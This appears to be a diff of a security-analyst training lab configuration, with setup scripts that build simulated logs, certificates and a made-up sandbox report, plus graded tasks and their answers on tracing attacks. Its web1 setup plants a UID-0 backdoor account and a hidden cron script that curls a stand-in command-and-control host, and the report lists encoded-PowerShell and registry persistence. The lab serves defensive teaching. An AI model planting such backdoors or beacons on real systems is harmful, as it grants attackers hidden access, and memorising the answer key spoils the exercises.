+Feb  8 09:11:00 web1 sshd-session[6150]: Failed password for invalid user test from 198.51.100.99 port 41140 ssh2
+Feb  8 09:11:03 web1 sshd-session[3210]: Failed password for invalid user oracle from 198.51.100.99 port 41147 ssh2
+Feb  8 09:11:06 web1 sshd-session[2610]: Failed password for backup from 198.51.100.99 port 41154 ssh2
+Feb  8 09:11:09 web1 sshd-session[3195]: Failed password for invalid user guest from 198.51.100.99 port 41161 ssh2
+Feb  8 09:11:12 web1 sshd-session[7389]: Failed password for root from 198.51.100.99 port 41168 ssh2
+Feb  8 09:11:15 web1 sshd-session[7811]: Failed password for admin from 198.51.100.99 port 41175 ssh2
+Feb  8 09:11:18 web1 sshd-session[8377]: Failed password for invalid user test from 198.51.100.99 port 41182 ssh2
+Feb  8 09:11:21 web1 sshd-session[8444]: Failed password for invalid user oracle from 198.51.100.99 port 41189 ssh2
+Feb  8 09:11:24 web1 sshd-session[7447]: Failed password for backup from 198.51.100.99 port 41196 ssh2
+Feb  8 09:11:27 web1 sshd-session[7776]: Failed password for invalid user guest from 198.51.100.99 port 41203 ssh2
+Feb  8 09:11:30 web1 sshd-session[4836]: Failed password for root from 198.51.100.99 port 41210 ssh2
+Feb  8 09:11:33 web1 sshd-session[6892]: Failed password for admin from 198.51.100.99 port 41217 ssh2
+Feb  8 09:11:36 web1 sshd-session[5573]: Failed password for invalid user test from 198.51.100.99 port 41224 ssh2
+Feb  8 09:11:39 web1 sshd-session[7380]: Failed password for invalid user oracle from 198.51.100.99 port 41231 ssh2
+Feb  8 09:11:42 web1 sshd-session[2408]: Failed password for backup from 198.51.100.99 port 41238 ssh2
+Feb  8 09:11:45 web1 sshd-session[4072]: Failed password for invalid user guest from 198.51.100.99 port 41245 ssh2
+Feb  8 09:11:48 web1 sshd-session[5357]: Failed password for root from 198.51.100.99 port 41252 ssh2
+Feb  8 09:11:51 web1 sshd-session[7685]: Failed password for admin from 198.51.100.99 port 41259 ssh2
+Feb  8 09:11:57 web1 sshd-session[7435]: Accepted password for backup from 198.51.100.99 port 41288 ssh2
+Feb  8 09:30:03 web1 sshd-session[5127]: Failed password for ana from 10.20.30.22 port 51877 ssh2
+Feb  8 09:30:15 web1 sshd-session[5127]: Accepted password for ana from 10.20.30.22 port 51877 ssh2
+END
+mkdir -p /home/analyst/answers
+chown -R analyst:analyst /home/analyst
+''']
+
+[[labs.tasks]]
+on = "soc"
+text = '''Someone put a quote and some SQL in a web address. Write their IP address in `~/answers/sql`.'''
+answer = '''
+grep '%27' access.log
+grep -i 'union' access.log
+echo 203.0.113.45 > ~/answers/sql
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/sql)" in '203.0.113.45') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Someone tried to get a script into a page. Write the path of that page in `~/answers/xss`, such as `/contact`.'''
+answer = '''
+grep -i '%3Cscript' access.log
+echo /search > ~/answers/xss
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/xss)" in '/search') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Someone added a command after a semicolon, and the server ran it. Write the name of the file they read in `~/answers/file`.'''
+answer = '''
+grep /status access.log
+echo /etc/passwd > ~/answers/file
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/file)" in '/etc/passwd') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Count the failed logins from each address in `secure`. Write the address with the most in `~/answers/guesser`.'''
+answer = '''
+grep 'Failed password' secure | grep -oE 'from [0-9.]+' | sort | uniq -c
+echo 198.51.100.99 > ~/answers/guesser
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/guesser)" in '198.51.100.99') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Did the guessing work? If it did, write the name of the account in `~/answers/account`.'''
+answer = '''
+grep Accepted secure | grep 198.51.100.99
+echo backup > ~/answers/account
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/account)" in 'backup') true ;; *) false ;; esac
+'''
+
+[[labs]]
+id = "ccnacbr-certificates"
+title = "Check three certificates"
+intro = """Three web servers have certificates that somebody has complained about. Copies of them are in `~/certificates`, with the certificate of the lab's own certificate authority, `ca.crt`. Today is 8 February 2027."""
+user = "analyst"
+consoles = ["soc"]
+captures = ["ca.crt", "www.crt", "old.crt", "shop.crt"]
+needs = ["packets"]
+
+[labs.servers.soc]
+packages = ["openssl"]
+setup = ["analyst", '''
+mkdir -p /home/analyst/certificates
+cp /srv/lab/*.crt /home/analyst/certificates/
+printf '10.20.40.80 www.lab.example.com\n10.20.40.81 old.lab.example.com\n10.20.40.82 shop.lab.example.com\n' >> /etc/hosts
+mkdir -p /home/analyst/answers
+chown -R analyst:analyst /home/analyst
+''']
+
+[[labs.tasks]]
+on = "soc"
+text = '''Show who `www.crt` is for, who issued it, and its dates.'''
+answer = '''
+cd certificates
+openssl x509 -in www.crt -noout -subject -issuer -dates
+'''
+ran = 'openssl x509'
+said = '[Ii]ssuer.*CN ?= ?Lab Example Root CA'
+
+[[labs.tasks]]
+on = "soc"
+text = '''A browser checks the name against the list of other names in the certificate. Show that list for `www.crt`.'''
+answer = '''
+openssl x509 -in www.crt -noout -ext subjectAltName
+'''
+ran = 'openssl x509'
+said = 'DNS:lab.example.com'
+
+[[labs.tasks]]
+on = "soc"
+text = '''Check all three against the certificate authority. Write the name of the file that has expired in `~/answers/expired`.'''
+answer = '''
+openssl verify -CAfile ca.crt www.crt old.crt shop.crt
+echo old.crt > ~/answers/expired
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/expired)" in 'old.crt'|'old') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''One of them wasn't signed by the certificate authority, because it signed itself. Write the name of that file in `~/answers/selfsigned`.'''
+answer = '''
+openssl x509 -in shop.crt -noout -subject -issuer
+echo shop.crt > ~/answers/selfsigned
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/selfsigned)" in 'shop.crt'|'shop') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Connect to `www.lab.example.com` on port 443. Write the name of the cipher suite you got in `~/answers/cipher`.'''
+answer = '''
+openssl s_client -connect www.lab.example.com:443 -CAfile ca.crt < /dev/null
+echo TLS_AES_256_GCM_SHA384 > ~/answers/cipher
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/cipher)" in 'TLS_AES_256_GCM_SHA384') true ;; *) false ;; esac
+'''
+
+[[labs]]
+id = "ccnacbr-profile"
+title = "Compare a server with its profile"
+intro = """web1 is an important server, so somebody wrote down what's normal for it in `/root/baseline.txt`. It's been acting strangely. Find four things that aren't in the profile, and write each one in the file that the task names."""
+user = "root"
+consoles = ["web1"]
+
+[labs.servers.web1]
+packages = ["httpd"]
+setup = ["analyst", '''
+dnf -q -y install vsftpd > /dev/null 2>&1
+systemctl enable -q --now httpd vsftpd
+firewall-cmd -q --permanent --add-service=http
+firewall-cmd -q --reload
+cat > /root/baseline.txt <<'END'
+What web1 should look like
+
+Listening ports     22 (sshd), 80 (httpd)
+Accounts with UID 0 root
+Jobs in /etc/cron.d 0hourly
+Services we added   httpd
+END
+cat > /usr/local/bin/helper <<'END'
+#!/bin/bash
+# Keeps running in the background.
+sleep infinity
+END
+cat > /etc/systemd/system/sys-helper.service <<'END'
+[Unit]
+Description=System helper
+
+[Service]
+ExecStart=/usr/local/bin/helper
+
+[Install]
+WantedBy=multi-user.target
+END
+chmod 755 /usr/local/bin/helper
+systemctl daemon-reload
+systemctl enable -q --now sys-helper
+useradd -o -u 0 -g 0 -M -d /root support
+cat > /etc/cron.d/backup-check <<'END'
+*/5 * * * * root /var/tmp/.check.sh
+END
+cat > /var/tmp/.check.sh <<'END'
+#!/bin/bash
+curl -s http://198.51.100.23:8080/ping > /dev/null
+END
+chmod 755 /var/tmp/.check.sh
+mkdir -p /root/answers
+''']
+
+[[labs.tasks]]
+on = "web1"
+text = '''Read the profile, then list the TCP ports that the server listens on. Write the one that shouldn't be open in `~/answers/port`.'''
+answer = '''
+cat baseline.txt
+ss -tlnp
+echo 21 > ~/answers/port
+'''
+check = '''
+case "$(tr -d ' \n' < /root/answers/port)" in '21'|'21/tcp') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "web1"
+text = '''List every account that has root's user ID, 0. Write the name of the extra one in `~/answers/account`.'''
+answer = '''
+awk -F: '$3 == 0' /etc/passwd
+echo support > ~/answers/account
+'''
+check = '''
+case "$(tr -d ' \n' < /root/answers/account)" in 'support') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "web1"
+text = '''Look for scheduled jobs that aren't in the profile. Write the path of the script that one of them runs in `~/answers/job`.'''
+answer = '''
+ls /etc/cron.d
+cat /etc/cron.d/backup-check
+cat /var/tmp/.check.sh
+echo /var/tmp/.check.sh > ~/answers/job
+'''
+check = '''
+case "$(tr -d ' \n' < /root/answers/job)" in '/var/tmp/.check.sh') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "web1"
+text = '''Look at the running processes. One of them runs a script from `/usr/local/bin`. Write the name of the service that started it in `~/answers/service`.'''
+answer = '''
+ps aux | grep /usr/local/bin
+grep -l /usr/local/bin /etc/systemd/system/*.service
+systemctl status sys-helper
+echo sys-helper > ~/answers/service
+'''
+check = '''
+case "$(tr -d ' \n' < /root/answers/service)" in 'sys-helper'|'sys-helper.service') true ;; *) false ;; esac
+'''
+
+[[labs]]
+id = "ccnacbr-logs"
+title = "Follow one alert to one computer"
+intro = """At 09:14:07 the intrusion prevention system saw a connection to a known command and control address. It sits outside the firewall, so every computer has the same address there. Use the five values in the alert to find out which computer it was."""
+user = "analyst"
+consoles = ["soc"]
+
+[labs.servers.soc]
+setup = ["analyst", '''
+cat > /home/analyst/ips.log <<'END'
+2027-02-08T08:52:11 priority=3 sid=1000204 msg="Old TLS version" proto=tcp src=203.0.113.10:58801 dst=198.51.100.80:443
+2027-02-08T09:14:07 priority=1 sid=1000771 msg="Known command and control address" proto=tcp src=203.0.113.10:51522 dst=198.51.100.23:8080
+2027-02-08T09:20:55 priority=3 sid=1000204 msg="Old TLS version" proto=tcp src=203.0.113.10:60112 dst=198.51.100.80:443
+END
+cat > /home/analyst/firewall.log <<'END'
+Feb 08 2027 08:41:26 fw1 : %ASA-6-302013: Built outbound TCP connection 88171 for outside:198.51.100.80/443 (198.51.100.80/443) to inside:10.20.30.31/62961 (203.0.113.10/62961)
+Feb 08 2027 08:41:28 fw1 : %ASA-6-302013: Built outbound TCP connection 88133 for outside:203.0.113.20/443 (203.0.113.20/443) to inside:10.20.30.44/59077 (203.0.113.10/59077)
+Feb 08 2027 08:41:49 fw1 : %ASA-6-302014: Teardown TCP connection 88171 for outside:198.51.100.80/443 to inside:10.20.30.31/62961 duration 0:00:23 bytes 42678 TCP FINs
+Feb 08 2027 08:42:14 fw1 : %ASA-6-302014: Teardown TCP connection 88133 for outside:203.0.113.20/443 to inside:10.20.30.44/59077 duration 0:00:46 bytes 29653 TCP FINs
+Feb 08 2027 08:44:23 fw1 : %ASA-6-302013: Built outbound TCP connection 88124 for outside:198.51.100.80/443 (198.51.100.80/443) to inside:10.20.30.44/53864 (203.0.113.10/53864)
+Feb 08 2027 08:45:08 fw1 : %ASA-6-302014: Teardown TCP connection 88124 for outside:198.51.100.80/443 to inside:10.20.30.44/53864 duration 0:00:45 bytes 23139 TCP FINs
+Feb 08 2027 08:45:37 fw1 : %ASA-6-302013: Built outbound TCP connection 88145 for outside:198.51.100.80/443 (198.51.100.80/443) to inside:10.20.30.44/59907 (203.0.113.10/59907)
+Feb 08 2027 08:46:35 fw1 : %ASA-6-302014: Teardown TCP connection 88145 for outside:198.51.100.80/443 to inside:10.20.30.44/59907 duration 0:00:58 bytes 68328 TCP FINs
+Feb 08 2027 08:51:20 fw1 : %ASA-6-302013: Built outbound TCP connection 88207 for outside:203.0.113.20/443 (203.0.113.20/443) to inside:10.20.30.22/51522 (203.0.113.10/51522)
+Feb 08 2027 08:51:29 fw1 : %ASA-6-302014: Teardown TCP connection 88207 for outside:203.0.113.20/443 to inside:10.20.30.22/51522 duration 0:00:09 bytes 8120 TCP FINs
+Feb 08 2027 08:55:06 fw1 : %ASA-6-302013: Built outbound TCP connection 88157 for outside:203.0.113.20/443 (203.0.113.20/443) to inside:10.20.30.31/50785 (203.0.113.10/50785)
+Feb 08 2027 08:55:42 fw1 : %ASA-6-302014: Teardown TCP connection 88157 for outside:203.0.113.20/443 to inside:10.20.30.31/50785 duration 0:00:36 bytes 33449 TCP FINs
+Feb 08 2027 09:01:21 fw1 : %ASA-6-302013: Built outbound TCP connection 88199 for outside:203.0.113.20/443 (203.0.113.20/443) to inside:10.20.30.44/60811 (203.0.113.10/60811)
+Feb 08 2027 09:01:53 fw1 : %ASA-6-302014: Teardown TCP connection 88199 for outside:203.0.113.20/443 to inside:10.20.30.44/60811 duration 0:00:32 bytes 38020 TCP FINs
+Feb 08 2027 09:02:11 fw1 : %ASA-4-106023: Deny tcp src outside:192.0.2.50/40122 dst inside:10.20.40.80/23 by access-group "OUTSIDE-IN" [0x0, 0x0]
+Feb 08 2027 09:05:11 fw1 : %ASA-4-106023: Deny tcp src outside:192.0.2.50/40123 dst inside:10.20.40.80/3389 by access-group "OUTSIDE-IN" [0x0, 0x0]
+Feb 08 2027 09:06:21 fw1 : %ASA-6-302013: Built outbound TCP connection 88179 for outside:198.51.100.80/443 (198.51.100.80/443) to inside:10.20.30.44/51135 (203.0.113.10/51135)
+Feb 08 2027 09:07:00 fw1 : %ASA-6-302014: Teardown TCP connection 88179 for outside:198.51.100.80/443 to inside:10.20.30.44/51135 duration 0:00:39 bytes 3388 TCP FINs
+Feb 08 2027 09:07:05 fw1 : %ASA-6-302013: Built outbound TCP connection 88129 for outside:198.51.100.80/443 (198.51.100.80/443) to inside:10.20.30.22/50104 (203.0.113.10/50104)
+Feb 08 2027 09:07:25 fw1 : %ASA-6-302014: Teardown TCP connection 88129 for outside:198.51.100.80/443 to inside:10.20.30.22/50104 duration 0:00:20 bytes 70460 TCP FINs
+Feb 08 2027 09:08:11 fw1 : %ASA-4-106023: Deny tcp src outside:203.0.113.200/55310 dst inside:10.20.40.80/445 by access-group "OUTSIDE-IN" [0x0, 0x0]
+Feb 08 2027 09:10:20 fw1 : %ASA-6-302013: Built outbound TCP connection 88169 for outside:203.0.113.20/443 (203.0.113.20/443) to inside:10.20.30.31/50381 (203.0.113.10/50381)
+Feb 08 2027 09:10:21 fw1 : %ASA-6-302013: Built outbound TCP connection 88191 for outside:203.0.113.20/443 (203.0.113.20/443) to inside:10.20.30.31/50094 (203.0.113.10/50094)
+Feb 08 2027 09:10:57 fw1 : %ASA-6-302014: Teardown TCP connection 88191 for outside:203.0.113.20/443 to inside:10.20.30.31/50094 duration 0:00:36 bytes 5697 TCP FINs
+Feb 08 2027 09:11:03 fw1 : %ASA-6-302014: Teardown TCP connection 88169 for outside:203.0.113.20/443 to inside:10.20.30.31/50381 duration 0:00:43 bytes 33014 TCP FINs
+Feb 08 2027 09:11:11 fw1 : %ASA-4-106023: Deny tcp src outside:192.0.2.50/40125 dst inside:10.20.40.80/22 by access-group "OUTSIDE-IN" [0x0, 0x0]
+Feb 08 2027 09:11:36 fw1 : %ASA-6-302013: Built outbound TCP connection 88153 for outside:203.0.113.20/443 (203.0.113.20/443) to inside:10.20.30.31/64093 (203.0.113.10/64093)
+Feb 08 2027 09:12:16 fw1 : %ASA-6-302014: Teardown TCP connection 88153 for outside:203.0.113.20/443 to inside:10.20.30.31/64093 duration 0:00:40 bytes 23715 TCP FINs
+Feb 08 2027 09:14:05 fw1 : %ASA-6-302013: Built outbound TCP connection 88215 for outside:198.51.100.23/8080 (198.51.100.23/8080) to inside:10.20.30.31/51522 (203.0.113.10/51522)
+Feb 08 2027 09:14:11 fw1 : %ASA-4-106023: Deny tcp src outside:198.51.100.7/61022 dst inside:10.20.40.80/23 by access-group "OUTSIDE-IN" [0x0, 0x0]
+Feb 08 2027 09:15:17 fw1 : %ASA-6-302014: Teardown TCP connection 88215 for outside:198.51.100.23/8080 to inside:10.20.30.31/51522 duration 0:01:12 bytes 48213 TCP FINs
+Feb 08 2027 09:17:11 fw1 : %ASA-4-106023: Deny tcp src outside:203.0.113.200/55311 dst inside:10.20.40.80/445 by access-group "OUTSIDE-IN" [0x0, 0x0]
+Feb 08 2027 09:17:24 fw1 : %ASA-6-302013: Built outbound TCP connection 88185 for outside:203.0.113.20/443 (203.0.113.20/443) to inside:10.20.30.22/54738 (203.0.113.10/54738)
+Feb 08 2027 09:18:13 fw1 : %ASA-6-302014: Teardown TCP connection 88185 for outside:203.0.113.20/443 to inside:10.20.30.22/54738 duration 0:00:49 bytes 3993 TCP FINs
+Feb 08 2027 09:20:11 fw1 : %ASA-4-106023: Deny tcp src outside:192.0.2.50/40130 dst inside:10.20.40.80/5900 by access-group "OUTSIDE-IN" [0x0, 0x0]
+Feb 08 2027 09:23:06 fw1 : %ASA-6-302013: Built outbound TCP connection 88198 for outside:203.0.113.20/443 (203.0.113.20/443) to inside:10.20.30.15/53269 (203.0.113.10/53269)
+Feb 08 2027 09:23:28 fw1 : %ASA-6-302014: Teardown TCP connection 88198 for outside:203.0.113.20/443 to inside:10.20.30.15/53269 duration 0:00:22 bytes 47174 TCP FINs
+Feb 08 2027 09:24:43 fw1 : %ASA-6-302013: Built outbound TCP connection 88137 for outside:203.0.113.20/443 (203.0.113.20/443) to inside:10.20.30.44/51033 (203.0.113.10/51033)
+Feb 08 2027 09:25:29 fw1 : %ASA-6-302014: Teardown TCP connection 88137 for outside:203.0.113.20/443 to inside:10.20.30.44/51033 duration 0:00:46 bytes 43220 TCP FINs
+Feb 08 2027 09:28:08 fw1 : %ASA-6-302013: Built outbound TCP connection 88187 for outside:203.0.113.20/443 (203.0.113.20/443) to inside:10.20.30.44/55303 (203.0.113.10/55303)
+Feb 08 2027 09:28:48 fw1 : %ASA-6-302014: Teardown TCP connection 88187 for outside:203.0.113.20/443 to inside:10.20.30.44/55303 duration 0:00:40 bytes 24972 TCP FINs
+Feb 08 2027 09:29:20 fw1 : %ASA-6-302013: Built outbound TCP connection 88162 for outside:198.51.100.80/443 (198.51.100.80/443) to inside:10.20.30.22/56173 (203.0.113.10/56173)
+Feb 08 2027 09:30:05 fw1 : %ASA-6-302014: Teardown TCP connection 88162 for outside:198.51.100.80/443 to inside:10.20.30.22/56173 duration 0:00:45 bytes 18830 TCP FINs
+END
+cat > /home/analyst/dhcp.log <<'END'
+Feb  8 08:31:02 dhcp1 dhcpd[812]: DHCPACK on 10.20.30.15 to 02:00:0a:14:1e:0f (pc15) via eth0
+Feb  8 08:33:47 dhcp1 dhcpd[812]: DHCPACK on 10.20.30.31 to 02:00:0a:14:1e:2a (laptop-ana) via eth0
+Feb  8 08:35:10 dhcp1 dhcpd[812]: DHCPACK on 10.20.30.22 to 02:00:0a:14:1e:16 (pc22) via eth0
+Feb  8 08:36:58 dhcp1 dhcpd[812]: DHCPACK on 10.20.30.44 to 02:00:0a:14:1e:2c (pc44) via eth0
+Feb  8 09:01:16 dhcp1 dhcpd[812]: DHCPRELEASE of 10.20.30.31 from 02:00:0a:14:1e:2a (laptop-ana) via eth0 (found)
+Feb  8 09:08:29 dhcp1 dhcpd[812]: DHCPACK on 10.20.30.31 to 02:00:0a:14:1e:5d (tablet-lobby) via eth0
+END
+mkdir -p /home/analyst/answers
+chown -R analyst:analyst /home/analyst
+''']
+
+[[labs.tasks]]
+on = "soc"
+text = '''Find the alert with priority 1 in `ips.log`. It has all five parts of the 5-tuple.'''
+answer = '''
+grep priority=1 ips.log
+'''
+ran = 'ips\.log'
+said = '51522'
+
+[[labs.tasks]]
+on = "soc"
+text = '''The firewall wrote down each translation. Find the connection in `firewall.log` with the same port, destination and time. Write the inside address in `~/answers/inside`.'''
+answer = '''
+grep 203.0.113.10/51522 firewall.log
+grep '198.51.100.23/8080' firewall.log
+echo 10.20.30.31 > ~/answers/inside
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/inside)" in '10.20.30.31') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Addresses move from one computer to another. Use `dhcp.log` to find out which one had that address at 09:14, and write its name in `~/answers/computer`.'''
+answer = '''
+grep 10.20.30.31 dhcp.log
+echo tablet-lobby > ~/answers/computer
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/computer)" in 'tablet-lobby') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''In the firewall's log, `106023` is a packet that was denied. Count those lines, and write the number in `~/answers/denied`.'''
+answer = '''
+grep -c 'ASA-4-106023' firewall.log
+echo 7 > ~/answers/denied
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/denied)" in '7') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Use a regular expression to list every different address that was denied, one on each line and in order, in `~/answers/addresses`.'''
+answer = '''
+grep 106023 firewall.log | grep -oE 'outside:([0-9]{1,3}\.){3}[0-9]{1,3}' | cut -d: -f2 | sort -u > ~/answers/addresses
+cat ~/answers/addresses
+'''
+check = '''
+test "$(grep -v '^$' /home/analyst/answers/addresses | sort -u | tr '\n' ' ')" = '192.0.2.50 198.51.100.7 203.0.113.200 '
+'''
+
+[[labs]]
+id = "ccnacbr-evidence"
+title = "Collect evidence that will stand up"
+intro = """pc15 is still running, and you've been asked to save what it knows before anyone turns it off. This terminal stands in for pc15. You've also been given an image of a USB stick, and three files from a colleague."""
+user = "analyst"
+consoles = ["soc"]
+
+[labs.servers.soc]
+setup = ["analyst", '''
+mkdir -p /home/analyst/case /home/analyst/handover
+cat > /home/analyst/case/usb.img <<'END'
+This stands for a copy of every byte on a USB stick.
+holiday-plan.txt
+prices.csv
+END
+cat > /home/analyst/handover/email.txt <<'END'
+From: promo@prize-draw.example
+Subject: Your password ends today
+END
+cat > /home/analyst/handover/firewall.txt <<'END'
+2027-02-08 09:14:05 10.20.30.31 198.51.100.23 8080 allowed
+END
+cat > /home/analyst/handover/photo.txt <<'END'
+IMG_2041 taken 2027-02-08 11:20 at desk 14
+END
+cd /home/analyst/handover
+sha256sum email.txt firewall.txt photo.txt > SHA256SUMS
+sed -i 's/allowed/denied/' firewall.txt
+mkdir -p /home/analyst/answers
+chown -R analyst:analyst /home/analyst
+''']
+
+[[labs.tasks]]
+on = "soc"
+text = '''Start with what disappears first. Save the network connections, who's logged in and the running processes, in that order, in `~/case/volatile.txt`. Put the date at the top, so that you know when you took them.'''
+answer = '''
+cd case
+(date; ss -tunap; who; ps aux) > volatile.txt
+less volatile.txt
+'''
+check = '''
+grep -q 2027 /home/analyst/case/volatile.txt
+grep -q 'Local Address' /home/analyst/case/volatile.txt
+grep -q 'COMMAND' /home/analyst/case/volatile.txt
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Work out the SHA-256 hash of `usb.img` before you touch it, and save the output in `~/case/usb.img.sha256`.'''
+answer = '''
+sha256sum usb.img > usb.img.sha256
+cat usb.img.sha256
+'''
+check = '''
+test "$(cut -d ' ' -f 1 /home/analyst/case/usb.img.sha256)" = "$(sha256sum /home/analyst/case/usb.img | cut -d ' ' -f 1)"
+grep -q 'usb.img$' /home/analyst/case/usb.img.sha256
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Make the original read-only for everybody, so that you can't change it by mistake.'''
+answer = '''
+chmod 444 usb.img
+ls -l usb.img
+'''
+check = '''
+case $(stat -c %a /home/analyst/case/usb.img) in 4[04][04]) true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Make a working copy in `~/work`, and check that its hash matches the one you saved.'''
+answer = '''
+mkdir ~/work
+cp usb.img ~/work/
+cd ~/work
+sha256sum -c ~/case/usb.img.sha256
+'''
+ran = '\b(sha256sum|cmp|openssl)\b'
+check = '''
+cmp -s /home/analyst/case/usb.img /home/analyst/work/usb.img
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Your colleague's files are in `~/handover`, with a list of their hashes. Check them, and write the name of the file that has changed since in `~/answers/changed`.'''
+answer = '''
+cd ~/handover
+sha256sum -c SHA256SUMS
+echo firewall.txt > ~/answers/changed
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/changed)" in 'firewall.txt') true ;; *) false ;; esac
+'''
+
+[[labs]]
+id = "ccnacbr-malware"
+title = "Turn a sandbox report into a search"
+intro = """Someone downloaded a picture that wouldn't open. A sandbox has already run it, and its report is in `report.json`. Find out what the file really is, then use the report to find every computer that has the same problem. The report's layout is made up for this lab."""
+user = "analyst"
+consoles = ["soc"]
+captures = ["beach.jpg"]
+needs = ["packets"]
+
+[labs.servers.soc]
+packages = ["binutils"]
+setup = ["analyst", '''
+cat > /home/analyst/report.json <<'END'
+{
+  "report": "A made-up sandbox report for practice",
+  "sample": {
+    "name": "beach.jpg",
+    "size": 3644,
+    "sha256": "0e7613b392887e79fa827ab0c3c6fa93bf2c03c48b4c598e37aa747fadc6a78e",
+    "type": "Windows program"
+  },
+  "score": 95,
+  "processes": [
+    { "id": 1, "parent": 0, "command": "C:\\Users\\test\\Downloads\\beach.jpg.exe" },
+    { "id": 2, "parent": 1, "command": "powershell.exe -WindowStyle Hidden -EncodedCommand SQBFAFgA" },
+    { "id": 3, "parent": 2, "command": "schtasks.exe /create /tn Updater /sc minute /mo 1 /tr C:\\ProgramData\\upd.exe" }
+  ],
+  "files": [
+    { "action": "created", "path": "C:\\ProgramData\\upd.exe", "sha256": "5f0c1d6b7e2a4938c1d0e9f8a7b6c5d4e3f2a1b0c9d8e7f6a5b4c3d2e1f0a9b8" },
+    { "action": "deleted", "path": "C:\\Users\\test\\Downloads\\beach.jpg.exe" }
+  ],
+  "registry": [
+    { "action": "set", "key": "HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run", "name": "Updater", "data": "C:\\ProgramData\\upd.exe" }
+  ],
+  "network": [
+    { "type": "dns", "query": "sync.time-check.example", "answer": "198.51.100.23" },
+    { "type": "http", "method": "GET", "url": "http://sync.time-check.example:8080/ping?id=TEST-PC", "agent": "updater/1.0" }
+  ]
+}
+END
+cat > /home/analyst/proxy.log <<'END'
+2027-02-08T09:01:53 10.20.30.31 "GET http://www.news.example/" 200 2466 "Mozilla/5.0"
+2027-02-08T09:07:15 10.20.30.15 "GET http://docs.example.com/guide" 200 3566 "Mozilla/5.0"
+2027-02-08T09:11:00 10.20.30.15 "GET http://sync.time-check.example:8080/ping?id=pc15" 200 132 "updater/1.0"
+2027-02-08T09:12:00 10.20.30.15 "GET http://sync.time-check.example:8080/ping?id=pc15" 200 132 "updater/1.0"
+2027-02-08T09:12:23 10.20.30.44 "GET http://www.lab.example.com/timesheet" 200 2059 "Mozilla/5.0"
+2027-02-08T09:12:25 10.20.30.22 "GET http://www.lab.example.com/timesheet" 200 8352 "Mozilla/5.0"
+2027-02-08T09:13:00 10.20.30.15 "GET http://sync.time-check.example:8080/ping?id=pc15" 200 132 "updater/1.0"
+2027-02-08T09:14:00 10.20.30.15 "GET http://sync.time-check.example:8080/ping?id=pc15" 200 132 "updater/1.0"
+2027-02-08T09:17:03 10.20.30.44 "GET http://time.example.net/" 200 885 "Mozilla/5.0"
+2027-02-08T09:20:48 10.20.30.15 "GET http://docs.example.com/guide" 200 8861 "Mozilla/5.0"
+2027-02-08T09:24:22 10.20.30.31 "GET http://www.news.example/" 200 1314 "Mozilla/5.0"
+2027-02-08T09:27:00 10.20.30.44 "GET http://sync.time-check.example:8080/ping?id=pc44" 200 132 "updater/1.0"
+2027-02-08T09:28:00 10.20.30.44 "GET http://sync.time-check.example:8080/ping?id=pc44" 200 132 "updater/1.0"
+2027-02-08T09:28:58 10.20.30.44 "GET http://time.example.net/" 200 2046 "Mozilla/5.0"
+2027-02-08T09:29:00 10.20.30.44 "GET http://sync.time-check.example:8080/ping?id=pc44" 200 132 "updater/1.0"
+2027-02-08T09:30:00 10.20.30.44 "GET http://sync.time-check.example:8080/ping?id=pc44" 200 132 "updater/1.0"
+2027-02-08T09:30:35 10.20.30.31 "GET http://time.example.net/" 200 8921 "Mozilla/5.0"
+2027-02-08T09:30:38 10.20.30.44 "GET http://time.example.net/" 200 3018 "Mozilla/5.0"
+2027-02-08T09:36:55 10.20.30.15 "GET http://www.news.example/" 200 8820 "Mozilla/5.0"
+2027-02-08T09:37:40 10.20.30.44 "GET http://www.news.example/" 200 7581 "Mozilla/5.0"
+2027-02-08T09:37:50 10.20.30.22 "GET http://time.example.net/" 200 5282 "Mozilla/5.0"
+2027-02-08T09:38:40 10.20.30.44 "GET http://docs.example.com/guide" 200 2293 "Mozilla/5.0"
+2027-02-08T09:38:48 10.20.30.22 "GET http://docs.example.com/guide" 200 3564 "Mozilla/5.0"
+2027-02-08T09:39:04 10.20.30.15 "GET http://time.example.net/" 200 1947 "Mozilla/5.0"
+2027-02-08T09:39:09 10.20.30.22 "GET http://www.lab.example.com/timesheet" 200 5800 "Mozilla/5.0"
+2027-02-08T09:40:35 10.20.30.15 "GET http://time.example.net/" 200 6626 "Mozilla/5.0"
+2027-02-08T09:41:25 10.20.30.31 "GET http://time.example.net/" 200 1556 "Mozilla/5.0"
+2027-02-08T09:44:28 10.20.30.15 "GET http://www.lab.example.com/timesheet" 200 5188 "Mozilla/5.0"
+2027-02-08T09:46:10 10.20.30.44 "GET http://time.example.net/" 200 2468 "Mozilla/5.0"
